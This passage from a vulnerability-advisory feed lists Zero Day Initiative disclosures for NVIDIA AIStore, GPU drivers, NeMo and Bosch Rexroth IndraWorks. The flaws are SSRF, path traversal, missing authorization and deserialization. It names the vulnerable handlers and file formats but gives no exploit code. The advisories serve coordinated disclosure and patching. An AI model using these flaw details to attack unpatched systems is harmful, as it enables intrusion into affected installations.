+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to initiate arbitrary server-side requests on affected installations of NVIDIA AIStore
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to initiate arbitrary server-side requests on affected installations of NVIDIA AIStore. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the ht backend. The issue results from the lack of proper validation of a URI prior to accessing resources. An attacker can leverage this vulnerability to initiate requests in the context of the service account.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://github.com/NVIDIA/product-security/blob/main/2026/5889/5889.md
+
+Disclosure Timeline
+
+2026-07-10 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1096: NVIDIA GPU Display Drivers NV_ESC_RM_ACCESS_REGISTRY Missing Authorization Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1096/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability
+
+Vulnerability Details
+
+This vulnerability allows local attackers to disclose sensitive information on affected installations of NVIDIA GPU Display Drivers. An attacker must first obtain the ability to execute low-privileged code on the target system, even if only within a container, in order to exploit this vulnerability.
+
+The specific flaw exists within the handling of NV_ESC_RM_ACCESS_REGISTRY IOCTL requests. The issue results from the lack of authorization prior to allowing access to functionality. An attacker can leverage this vulnerability to disclose information in the context of the kernel on the target host system.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://nvidia.custhelp.com/app/answers/detail/a_id/5861
+
+Disclosure Timeline
+
+2026-07-24 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1095: NVIDIA AIStore Promote API External Control of File Path Information Disclosure Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1095/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to disclose sensitive information on affected installations of NVIDIA AIStore
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to disclose sensitive information on affected installations of NVIDIA AIStore. Authentication is not required to exploit this vulnerability.
+
+The specific flaw exists within the Promote API handler. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this vulnerability to disclose sensitive information in the context of the service account.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://github.com/NVIDIA/product-security/blob/main/2026/5889/5889.md
+
+Disclosure Timeline
+
+2026-07-22 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+2026-11-24 - Advisory Updated
+
+Credit
+
+Rocco Calvi (@TecR0c) with TecSecurity
+
+### [ZDI-26-1094: NVIDIA NeMo Framework nemo File Parsing Directory Traversal Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1094/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA NeMo Framework
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of NVIDIA NeMo Framework. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the handling of NeMo checkpoint files. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+NVIDIA has issued an update to correct this vulnerability. More details can be found at: https://nvidia.custhelp.com/app/answers/detail/a_id/5885
+
+Disclosure Timeline
+
+2026-05-28 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1093: Bosch Rexroth IndraWorks CTAPRJ.ZIP File Parsing Directory Traversal Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1093/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to create arbitrary files on affected installations of Bosch Rexroth IndraWorks
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to create arbitrary files on affected installations of Bosch Rexroth IndraWorks. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of CTAPRJ.ZIP files. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this vulnerability to execute code in the context of the current user.
+
+Additional Details
+
+Bosch Rexroth has issued an update to correct this vulnerability. More details can be found at: https://www.boschrexroth.com/en/de/media-details/01a1c56e-eeed-7020-a9a0-532efc23e915
+
+Disclosure Timeline
+
+2026-03-31 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1092: Bosch Rexroth IndraWorks MTX XIWP File Parsing Directory Traversal Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1092/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to create arbitrary files on affected installations of Bosch Rexroth IndraWorks MTX
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to create arbitrary files on affected installations of Bosch Rexroth IndraWorks MTX. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of XIWP files. The issue results from the lack of proper validation of a user-supplied path prior to using it in file operations. An attacker can leverage this in conjunction with other vulnerabilities to execute arbitrary code in the context of the current user.
+
+Additional Details
+
+Bosch Rexroth has issued an update to correct this vulnerability. More details can be found at: https://www.boschrexroth.com/en/de/media-details/01a1c56e-eeed-7020-a9a0-532efc23e915
+
+Disclosure Timeline
+
+2026-05-20 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1091: Bosch Rexroth IndraWorks MTX XIWP File Parsing Deserialization of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1091/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Bosch Rexroth IndraWorks
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Bosch Rexroth IndraWorks. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of XIWP files. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Bosch Rexroth has issued an update to correct this vulnerability. More details can be found at: https://www.boschrexroth.com/en/de/media-details/01a1c56e-eeed-7020-a9a0-532efc23e915
+
+Disclosure Timeline
+
+2026-03-11 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1090: Bosch Rexroth IndraWorks MTX XIWP File Parsing Deserialization of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1090/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Bosch Rexroth IndraWorks
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Bosch Rexroth IndraWorks. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of XIWP files. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Bosch Rexroth has issued an update to correct this vulnerability. More details can be found at: https://www.boschrexroth.com/en/de/media-details/01a1c56e-eeed-7020-a9a0-532efc23e915
+
+Disclosure Timeline
+
+2026-03-11 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1089: Bosch Rexroth IndraWorks MTX IWZ File Parsing Deserialization of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1089/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Bosch Rexroth IndraWorks
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Bosch Rexroth IndraWorks. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of IWZ files. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Bosch Rexroth has issued an update to correct this vulnerability. More details can be found at: https://www.boschrexroth.com/en/de/media-details/01a1c56e-eeed-7020-a9a0-532efc23e915
+
+Disclosure Timeline
+
+2026-05-20 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1088: Bosch Rexroth IndraWorks XIWP File Parsing Deserialization Of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1088/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Bosch Rexroth IndraWorks
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Bosch Rexroth IndraWorks. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of XIWP files. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Bosch Rexroth has issued an update to correct this vulnerability. More details can be found at: https://www.boschrexroth.com/en/de/media-details/01a1c56e-eeed-7020-a9a0-532efc23e915
+
+Disclosure Timeline
+
+2025-12-18 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1087: Bosch Rexroth IndraWorks XML Print Settings File Parsing Deserialization Of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1087/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Bosch Rexroth IndraWorks
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Bosch Rexroth IndraWorks. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of XML files to set print settings. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Bosch Rexroth has issued an update to correct this vulnerability. More details can be found at: https://www.boschrexroth.com/en/de/media-details/01a1c56e-eeed-7020-a9a0-532efc23e915
+
+Disclosure Timeline
+
+2025-12-09 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
+
+### [ZDI-26-1086: Bosch Rexroth IndraWorks XIWP File Parsing Deserialization Of Untrusted Data Remote Code Execution Vulnerability](http://www.zerodayinitiative.com/advisories/ZDI-26-1086/)
+2026-11-24 · ZDI Published Advisories
+Evidence: first-party · single source · full text
+
+> Vulnerability Details This vulnerability allows remote attackers to execute arbitrary code on affected installations of Bosch Rexroth IndraWorks
+
+Vulnerability Details
+
+This vulnerability allows remote attackers to execute arbitrary code on affected installations of Bosch Rexroth IndraWorks. User interaction is required to exploit this vulnerability in that the target must visit a malicious page or open a malicious file.
+
+The specific flaw exists within the parsing of XIWP files. The issue results from the lack of proper validation of user-supplied data, which can result in deserialization of untrusted data. An attacker can leverage this vulnerability to execute code in the context of the current process.
+
+Additional Details
+
+Bosch Rexroth has issued an update to correct this vulnerability. More details can be found at: https://www.boschrexroth.com/en/de/media-details/01a1c56e-eeed-7020-a9a0-532efc23e915
+
+Disclosure Timeline
+
+2025-12-09 - Vulnerability reported to vendor
+
+2026-11-24 - Coordinated public release of advisory
 
 ### [(R2) Stand-alone Security Patch Available for Tenable Enclave Security Versions 1.7.1, 1.8.2, 1.9.2](https://www.tenable.com/security/tns-2026-41)
 2026-11-23 · Tenable Product Security Advisories · Tenable
